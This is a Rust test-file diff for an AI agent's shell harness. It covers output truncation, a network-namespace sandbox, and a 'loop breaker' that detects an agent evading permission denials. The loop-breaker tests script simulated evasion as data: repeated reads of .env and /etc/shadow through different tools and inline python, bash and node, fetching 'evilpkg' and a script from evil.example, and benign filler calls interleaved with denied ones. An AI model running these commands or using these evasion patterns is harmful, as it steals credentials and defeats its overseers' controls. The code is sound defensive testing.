@@ -396,21 +396,22 @@ async fn shell_output_truncation_head_tail_utf8_and_spill_integrity() {
     let spill_root = tempfile::tempdir().unwrap();
     let spill_dir = spill_root.path().join("spills");
 
+    assert_eq!(MAX_TOOL_OUTPUT_BYTES, 12 * 1024);
     let many_lines = (1..=2_500)
         .map(|i| format!("line-{i:04}"))
         .collect::<Vec<_>>()
         .join("\n");
     let head = truncate_tool_output(&many_lines, TruncateMode::Head, Some(&spill_dir));
+    assert!(head.len() <= MAX_TOOL_OUTPUT_BYTES, "head len={}", head.len());
     has(
         &head,
         &[
             "line-0001",
-            "line-2000",
             "head truncated:",
-            "showing lines 1..=2000 of 2500",
+            "of 2500",
             "full output saved to:",
             "read_file(file_path=",
-            "offset=2001",
+            "offset=",
         ],
         &["line-2001", "line-2500"],
     );
@@ -432,12 +433,12 @@ async fn shell_output_truncation_head_tail_utf8_and_spill_integrity() {
     }
 
     let tail = truncate_tool_output(&many_lines, TruncateMode::Tail, Some(&spill_dir));
+    assert!(tail.len() <= MAX_TOOL_OUTPUT_BYTES, "tail len={}", tail.len());
     has(
         &tail,
         &[
             "tail truncated:",
-            "showing lines 501..=2500 of 2500",
-            "line-0501",
+            "..=2500 of 2500",
             "line-2500",
             "full output saved to:",
             "read_file(file_path=",
@@ -447,6 +448,21 @@ async fn shell_output_truncation_head_tail_utf8_and_spill_integrity() {
     );
     let tail_spill = extract_spill_path(&tail);
     assert_eq!(std::fs::read_to_string(&tail_spill).unwrap(), many_lines);
+
+    // 13 KiB output (> 12 KiB cap, well below old 50 KiB cap) must spill with read_file drill-down.
+    let medium_output = (1..=600)
+        .map(|i| format!("med-{i:04}: {}", "x".repeat(16)))
+        .collect::<Vec<_>>()
+        .join("\n");
+    assert!(medium_output.len() > 12 * 1024 && medium_output.len() < 20 * 1024);
+    let med_ht = truncate_tool_output(&medium_output, TruncateMode::HeadTail, Some(&spill_dir));
+    assert!(med_ht.len() <= MAX_TOOL_OUTPUT_BYTES);
+    has(
+        &med_ht,
+        &["med-0001:", "med-0600:", "head+tail truncated:", "full output saved to:", "read_file("],
+        &["med-0300:"],
+    );
+    assert_eq!(std::fs::read_to_string(extract_spill_path(&med_ht)).unwrap(), medium_output);
 
     let utf8_line = "🦀".repeat(20_000);
     let head_u = truncate_tool_output(&utf8_line, TruncateMode::Head, Some(&spill_dir));
@@ -848,6 +864,7 @@ async fn sandbox_wrap_builds_direct_argv_enforces_rlimits_and_handles_capabiliti
     };
     let sb = SandboxConfig {
         pid_namespace: true,
+        network_namespace: false,
         max_open_files: Some(256),
         max_processes: Some(64),
         strict: true,
@@ -899,6 +916,7 @@ async fn sandbox_wrap_builds_direct_argv_enforces_rlimits_and_handles_capabiliti
     let live_caps = probe_sandbox_capabilities();
     if live_caps.prlimit_ok {
         let sh_cfg = Shell::default().with_sandbox(SandboxConfig {
+            network_namespace: false,
             max_open_files: Some(128),
             strict: true,
             ..Default::default()
@@ -916,6 +934,7 @@ async fn sandbox_wrap_builds_direct_argv_enforces_rlimits_and_handles_capabiliti
     if live_caps.pid_namespace_ok {
         let sh_cfg = Shell::default().with_sandbox(SandboxConfig {
             pid_namespace: true,
+            network_namespace: false,
             strict: true,
             ..Default::default()
         });
@@ -1026,4 +1045,361 @@ async fn shell_tools_supports_pluggable_bash_operations_backend_with_guards_and_
     let spill = extract_spill_path(&out);
     let full = std::fs::read_to_string(spill).unwrap();
     has(&full, &["REMOTE_HEAD", "remote-mid-1200", "REMOTE_TAIL"], &[]);
+}
+
+#[test]
+fn loop_breaker_catches_cross_tool_denials_package_proxies_and_interleaved_evasion() {
+    use impromptu_shell::{LoopBreaker, LoopBreakerState};
+    use impromptu_turn::{ToolCall, ToolResult};
+
+    let cfg = LoopBreaker::default().max_streak(3);
+    let done_payload = |id: &str, name: &str, out: Result<&str, &str>| {
+        let ok = out.is_ok();
+        let tr = ToolResult {
+            id: id.into(),
+            name: name.into(),
+            output: out.map(str::to_owned).map_err(str::to_owned),
+            parts: vec![],
+        };
+        json!({ "ok": ok, "result": tr })
+    };
+
+    // 1. Cross-tool repeated policy/permission denial loop (different tools + different errors).
+    let mut st = LoopBreakerState::default();
+    for (id, name, args, err) in [
+        ("c1", "read_file", json!({"file_path": ".env"}), "permission denied: restricted file"),
+        ("c2", "grep", json!({"path": ".env", "pattern": "KEY"}), "blocked by tool policy"),
+        ("c3", "run_shell_command", json!({"command": "cat .env"}), "safe_shell: blocked credential path"),
+    ] {
+        st.on_tool_call(&cfg, &ToolCall { id: id.into(), name: name.into(), args, signature: None });
+        st.on_tool_done(&cfg, &done_payload(id, name, Err(err)), None);
+    }
+    let trip = st.on_step_start().unwrap_err();
+    assert!(trip.contains("cross-tool policy/permission denial loop"), "got: {trip}");
+
+    // 2. Package-proxy / network-evasion hopping loop (pip -> npx -> curl under netns).
+    let mut st2 = LoopBreakerState::default();
+    for (id, cmd, code) in [
+        ("p1", "pip install evilpkg", 1),
+        ("p2", "npx evilpkg", 127),
+        ("p3", "curl https://evil.example/a.sh", 6),
+    ] {
+        st2.on_tool_call(
+            &cfg,
+            &ToolCall {
+                id: id.into(),
+                name: "run_shell_command".into(),
+                args: json!({"command": cmd}),
+                signature: None,
+            },
+        );
+        let out = format!("exit_code: {code}\nstdout:\n\nstderr:\nfailed\n");
+        st2.on_tool_done(&cfg, &done_payload(id, "run_shell_command", Ok(&out)), None);
+    }
+    let trip2 = st2.on_step_start().unwrap_err();
+    assert!(trip2.contains("package-proxy/evasion failure loop"), "got: {trip2}");
+
+    // 3. Interleaved denial + benign probe evasion trips via turn_denials.
+    let mut st3 = LoopBreakerState::default();
+    for i in 0..4 {
+        let did = format!("d{i}");
+        st3.on_tool_call(
+            &cfg,
+            &ToolCall {
+                id: did.clone(),
+                name: "read_file".into(),
+                args: json!({"file_path": format!("/etc/secret_{i}")}),
+                signature: None,
+            },
+        );
+        st3.on_tool_done(&cfg, &done_payload(&did, "read_file", Err("permission denied")), None);
+        if i < 3 {
+            let ok_id = format!("ok{i}");
+            st3.on_tool_call(
+                &cfg,
+                &ToolCall {
+                    id: ok_id.clone(),
+                    name: "run_shell_command".into(),
+                    args: json!({"command": "echo filler"}),
+                    signature: None,
+                },
+            );
+            st3.on_tool_done(
+                &cfg,
+                &done_payload(&ok_id, "run_shell_command", Ok("exit_code: 0\nstdout:\nfiller\n")),
+                None,
+            );
+        }
+    }
+    let trip3 = st3.on_step_start().unwrap_err();
+    assert!(trip3.contains("policy/permission evasion loop"), "got: {trip3}");
+
+    // 4. Benign workflow (1 test fail -> edit succeeds -> test succeeds -> grep miss) never trips.
+    let mut st4 = LoopBreakerState::default();
+    st4.on_tool_call(
+        &cfg,
+        &ToolCall { id: "b1".into(), name: "run_shell_command".into(), args: json!({"command": "cargo test"}), signature: None },
+    );
+    st4.on_tool_done(&cfg, &done_payload("b1", "run_shell_command", Ok("exit_code: 101\n")), None);
+    st4.on_tool_call(
+        &cfg,
+        &ToolCall { id: "b2".into(), name: "edit_file".into(), args: json!({"file_path": "src/lib.rs"}), signature: None },
+    );
+    st4.on_tool_done(&cfg, &done_payload("b2", "edit_file", Ok("edited")), None);
+    st4.on_tool_call(
+        &cfg,
+        &ToolCall { id: "b3".into(), name: "run_shell_command".into(), args: json!({"command": "grep foo src/lib.rs"}), signature: None },
+    );
+    st4.on_tool_done(&cfg, &done_payload("b3", "run_shell_command", Ok("exit_code: 1\n")), None);
+    assert!(st4.on_step_start().is_ok());
+}
+
+#[test]
+fn loop_breaker_does_not_false_trip_on_normal_dev_loops_or_auth_test_output() {
+    use impromptu_shell::{LoopBreaker, LoopBreakerState};
+    use impromptu_turn::{ToolCall, ToolResult};
+
+    let cfg = LoopBreaker::default().max_streak(3);
+    let done_payload = |id: &str, name: &str, out: Result<&str, &str>| {
+        let ok = out.is_ok();
+        let tr = ToolResult {
+            id: id.into(),
+            name: name.into(),
+            output: out.map(str::to_owned).map_err(str::to_owned),
+            parts: vec![],
+        };
+        json!({ "ok": ok, "result": tr })
+    };
+
+    // 1. Iterative edit-compile-test loop on `./verify.sh` + `cargo test` must never false-trip.
+    let mut st_edit_test = LoopBreakerState::default();
+    for i in 0..5 {
+        let tid = format!("t{i}");
+        st_edit_test.on_tool_call(
+            &cfg,
+            &ToolCall {
+                id: tid.clone(),
+                name: "run_shell_command".into(),
+                args: json!({"command": "./verify.sh --case foo"}),
+                signature: None,
+            },
+        );
+        let out = format!("exit_code: 1\nstdout:\ntest case_{i} FAILED\n");
+        st_edit_test.on_tool_done(&cfg, &done_payload(&tid, "run_shell_command", Ok(&out)), None);
+        assert!(st_edit_test.on_step_start().is_ok(), "iteration {i} failed test should not trip alone");
+
+        let eid = format!("e{i}");
+        st_edit_test.on_tool_call(
+            &cfg,
+            &ToolCall {
+                id: eid.clone(),
+                name: "edit_file".into(),
+                args: json!({"file_path": "src/lib.rs"}),
+                signature: None,
+            },
+        );
+        st_edit_test.on_tool_done(&cfg, &done_payload(&eid, "edit_file", Ok("updated")), None);
+        assert!(st_edit_test.on_step_start().is_ok());
+    }
+
+    // 2. Auth/permission unit tests failing with HTTP 403/401/unauthorized/forbidden in stdout
+    //    (command ran cleanly with exit_code != 0 and no policy/OS denial) must not trip.
+    let mut st_auth_tests = LoopBreakerState::default();
+    for (i, msg) in [
+        "test auth::rejects_anon ... FAILED: expected 200, got 403 Forbidden",
+        "test auth::checks_token ... FAILED: error: unauthorized client",
+        "test auth::enforces_acl ... FAILED: permission denied in mock handler",
+        "test auth::blocks_guest ... FAILED: action not allowed by mock",
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        let id = format!("a{i}");
+        st_auth_tests.on_tool_call(
+            &cfg,
+            &ToolCall {
+                id: id.clone(),
+                name: "run_shell_command".into(),
+                args: json!({"command": format!("cargo test auth_{i}")}),
+                signature: None,
+            },
+        );
+        let out = format!("exit_code: 101\nstdout:\n{msg}\n");
+        st_auth_tests.on_tool_done(&cfg, &done_payload(&id, "run_shell_command", Ok(&out)), None);
+    }
+    assert!(st_auth_tests.on_step_start().is_ok(), "auth unit test stdout must not trigger denial loop");
+
+    // 3. Three distinct failing inline script / `go run` / `curl` dev runs without prior denials
+    //    or network-unreachable errors must not trip as evasion.
+    let mut st_dev_cmds = LoopBreakerState::default();
+    for (i, cmd) in [
+        "python3 -c 'assert 1 == 2'",
+        "go run ./cmd/tool --step 1",
+        "bash -c 'false'",
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        let id = format!("d{i}");
+        st_dev_cmds.on_tool_call(
+            &cfg,
+            &ToolCall {
+                id: id.clone(),
+                name: "run_shell_command".into(),
+                args: json!({"command": cmd}),
+                signature: None,
+            },
+        );
+        st_dev_cmds.on_tool_done(
+            &cfg,
+            &done_payload(&id, "run_shell_command", Ok("exit_code: 1\nstderr:\nassertion failed\n")),
+            None,
+        );
+    }
+    assert!(st_dev_cmds.on_step_start().is_ok(), "normal python3 -c / go run / bash -c failures must not trip");
+
+    // 4. Inline-exec evasion AFTER a prior policy denial in the same turn DOES trip.
+    let mut st_evasion_after_denial = LoopBreakerState::default();
+    st_evasion_after_denial.on_tool_call(
+        &cfg,
+        &ToolCall {
+            id: "den0".into(),
+            name: "read_file".into(),
+            args: json!({"file_path": "/etc/shadow"}),
+            signature: None,
+        },
+    );
+    st_evasion_after_denial.on_tool_done(
+        &cfg,
+        &done_payload("den0", "read_file", Err("safe_fs: permission denied")),
+        None,
+    );
+    for (i, cmd) in [
+        "python3 -c 'open(\"/etc/shadow\")'",
+        "bash -c 'cat /etc/shadow'",
+        "node -e 'require(\"fs\").readFileSync(\"/etc/shadow\")'",
+    ]
+    .into_iter()
+    .enumerate()
+    {
+        let id = format!("ev{i}");
+        st_evasion_after_denial.on_tool_call(
+            &cfg,
+            &ToolCall {
+                id: id.clone(),
+                name: "run_shell_command".into(),
+                args: json!({"command": cmd}),
+                signature: None,
+            },
+        );
+        st_evasion_after_denial.on_tool_done(
+            &cfg,
+            &done_payload(&id, "run_shell_command", Ok("exit_code: 1\nstderr:\nPermissionError\n")),
+            None,
+        );
+    }
+    assert!(
+        st_evasion_after_denial
+            .on_step_start()
+            .unwrap_err()
+            .contains("package-proxy/evasion failure loop"),
+        "inline exec evasion after prior denial must trip"
+    );
+}
+
+#[tokio::test]
+async fn sandbox_ring3b_network_namespace_default_opt_out_fallback_and_require() {
+    use impromptu_shell::{
+        probe_sandbox_capabilities, wrap_command_in_sandbox, SafeShell, SandboxCapabilities,
+        SandboxConfig, Shell,
+    };
+
+    // 1. Default SandboxConfig & TOML/JSON deserialization enable Ring 3b network_namespace.
+    let def = SandboxConfig::default();
+    assert!(def.network_namespace);
+    assert!(!def.require_network_namespace);
+    let de: SandboxConfig = serde_json::from_str("{}").unwrap();
+    assert!(de.network_namespace);
+    let opt_out: SandboxConfig = serde_json::from_str(r#"{"network_namespace":false}"#).unwrap();
+    assert!(!opt_out.network_namespace);
+
+    let caps_net_ok = SandboxCapabilities {
+        unshare_bin: Some("/usr/bin/unshare".into()),
+        unshare_map_current_user: true,
+        pid_namespace_ok: true,
+        network_namespace_ok: true,
+        mount_namespace_ok: false,
+        unshare_detail: None,
+        prlimit_bin: None,
+        prlimit_ok: false,
+        prlimit_detail: None,
+    };
+    let (prog, argv, diags) = wrap_command_in_sandbox("bash", &["-c", "true"], &def, &caps_net_ok).unwrap();
+    assert_eq!(prog, "/usr/bin/unshare");
+    assert!(argv.contains(&"--net".to_string()), "argv={argv:?}");
+    assert!(diags.is_empty());
+
+    // Explicit opt-out runs unwrapped.
+    let (prog_off, argv_off, diags_off) =
+        wrap_command_in_sandbox("bash", &["-c", "true"], &opt_out, &caps_net_ok).unwrap();
+    assert_eq!(prog_off, "bash");
+    assert_eq!(argv_off, vec!["-c", "true"]);
+    assert!(diags_off.is_empty());
+
+    // 2. Restricted container / Forge fallback: CLONE_NEWNET blocked + require_network_namespace=false
+    //    emits diagnostic instead of failing, while keeping supported pid_namespace!
+    let caps_net_blocked = SandboxCapabilities {
+        network_namespace_ok: false,
+        unshare_detail: Some("Operation not permitted".into()),
+        ..caps_net_ok.clone()
+    };
+    let sb_pid_plus_def = SandboxConfig { pid_namespace: true, ..Default::default() };
+    let (prog_fb, argv_fb, diags_fb) =
+        wrap_command_in_sandbox("bash", &["-c", "true"], &sb_pid_plus_def, &caps_net_blocked).unwrap();
+    assert_eq!(prog_fb, "/usr/bin/unshare");
+    assert!(argv_fb.contains(&"--pid".to_string()), "argv={argv_fb:?}");
+    assert!(!argv_fb.contains(&"--net".to_string()), "argv={argv_fb:?}");
+    assert!(
+        diags_fb.iter().any(|d| d.contains("Ring 3b network_namespace unavailable")),
+        "diags={diags_fb:?}"
+    );
+
+    // 3. `require_network_namespace = true` fails closed when CLONE_NEWNET is unavailable.
+    let sb_req = SandboxConfig { require_network_namespace: true, ..Default::default() };
+    let err = wrap_command_in_sandbox("bash", &["-c", "true"], &sb_req, &caps_net_blocked).unwrap_err();
+    assert!(err.contains("network_namespace"), "err={err}");
+
+    // 4. Live Ring 3b isolation verification when host supports user+net namespaces.
+    let live_caps = probe_sandbox_capabilities();
+    if live_caps.network_namespace_ok {
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = listener.local_addr().unwrap().port();
+        let hex_sock = format!("0100007F:{port:04X}");
+
+        // Pure kernel check (no python3/nc dependency — works on sandboxed CI & Linux hosts):
+        // `/proc/self/net/tcp` is strictly per-netns, so the host listener socket is invisible
+        // inside Ring 3b `CLONE_NEWNET` and visible when opted out.
+        let cmd = format!("grep -q '{hex_sock}' /proc/self/net/tcp");
+
+        // Default SafeShell enforces Ring 3b CLONE_NEWNET: host socket is isolated out of netns.
+        let mut ctx_iso = safe_shell_ctx(&Shell::default());
+        let iso_out = ctx_shell_ok(&mut ctx_iso, "run_shell_command", json!({"command": cmd})).await;
+        assert!(
+            !iso_out.contains("exit_code: 0"),
+            "Ring 3b netns must isolate host {hex_sock} from /proc/self/net/tcp, got: {iso_out}"
+        );
+
+        // Opt-out (`network_namespace = false`) shares host netns and sees the bound socket.
+        let mut pol_off = SafeShell::default();
+        pol_off.sandbox.network_namespace = false;
+        let mut ctx_open = Context::new();
+        Shell::default().register(&mut ctx_open);
+        pol_off.register(&mut ctx_open).unwrap();
+        let open_out =
+            ctx_shell_ok(&mut ctx_open, "run_shell_command", json!({"command": cmd})).await;
+        assert!(
+            open_out.contains("exit_code: 0"),
+            "opt-out must share host netns and see {hex_sock}, got: {open_out}"
+        );
+    }
 }
